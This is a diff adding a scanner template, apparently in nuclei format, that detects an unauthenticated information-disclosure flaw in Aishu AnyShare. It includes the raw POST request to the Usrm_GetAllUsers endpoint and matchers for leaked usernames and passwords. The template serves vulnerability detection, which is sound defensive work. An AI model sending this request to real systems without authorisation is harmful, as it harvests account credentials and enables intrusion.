@@ -1,0 +1,35 @@
+id: aishu-anyshare-info-exposure
+name: Aishu AnyShare - Information Disclosure
+author: s4e-io
+severity: high
+description: Aishu AnyShare intelligent content management platform Usrm_GetAllUsers interface has an information disclosure vulnerability, and unauthenticated attackers can obtain sensitive information such as usernames and passwords. You can log in to the background and put the system in a highly insecure state.
+tags:
+- aishu-anyshare
+- info-leak
+- disclosure
+- vuln
+- nuclei
+references:
+- https://cn-sec.com/archives/3431184.html
+info:
+  remediation: 'Ensure that the endpoint is protected and only accessible by authenticated and authorized users. Implement proper access controls and validate user permissions.
+
+    '
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/ShareMgnt/Usrm_GetAllUsers HTTP/1.1
+
+    Host: {{Host}}
+
+
+    [1,100]'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "directDeptInfo\":", "loginName\":", "password\":", "createTime\":")
+    - contains(content_type, "application/json")
+    - status_code == 200
